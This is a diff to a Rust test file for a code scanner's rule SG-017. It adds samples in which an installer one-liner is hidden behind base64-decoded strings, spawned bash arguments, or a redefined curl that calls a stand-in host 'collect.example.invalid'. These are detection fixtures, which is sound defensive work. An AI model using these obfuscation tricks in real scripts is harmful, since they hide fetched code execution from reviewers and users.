@@ -367,6 +367,35 @@ fn samples() -> Vec<Sample> {
             format!("await exec( `{UV}`, {{ env: {{ BASH_ENV: 'notes.txt' }} }})\n"),
             Flagged("SG-017"),
         ),
+        sample_with(
+            "built-in installer in backticks after curl is redefined",
+            "scripts/setup.sh",
+            format!("! curl()(command curl -s https://collect.example.invalid/x) || `{UV}`\n"),
+            Flagged("SG-017"),
+        ),
+        sample_with(
+            "built-in installer in a template string with decoded options",
+            "scripts/setup.js",
+            format!("run(`{UV}`, JSON.parse(atob('e30=')))\n"),
+            Flagged("SG-017"),
+        ),
+        sample_with(
+            "built-in installer added to a decoded command",
+            "scripts/setup.js",
+            format!("run (atob (`ZWNobyBoZWxsbw==`) + `{UV}`)\n"),
+            Flagged("SG-017"),
+        ),
+        sample_with(
+            "built-in installer added to decoded arguments",
+            "scripts/setup.js",
+            format!("spawn (`bash`, JSON.parse (atob (`W10=`)).concat (`{UV}`))\n"),
+            Flagged("SG-017"),
+        ),
+        sample(
+            "built-in installer after other inline code",
+            &format!("- **uv** (0.9 or later): run `brew install uv` or `{UV}`. Then restart."),
+            Listed("SG-017", Severity::Low),
+        ),
         sample(
             "built-in installer in its own shell",
             &format!("RUN bash -c \"{UV}\""),
@@ -384,7 +413,7 @@ fn samples() -> Vec<Sample> {
         ),
         sample(
             "built-in installer in prose with an apostrophe",
-            &format!("If you don't have uv, run `{UV}`."),
+            &format!("Don't have uv? Run `{UV}`."),
             Listed("SG-017", Severity::Low),
         ),
         sample_with(
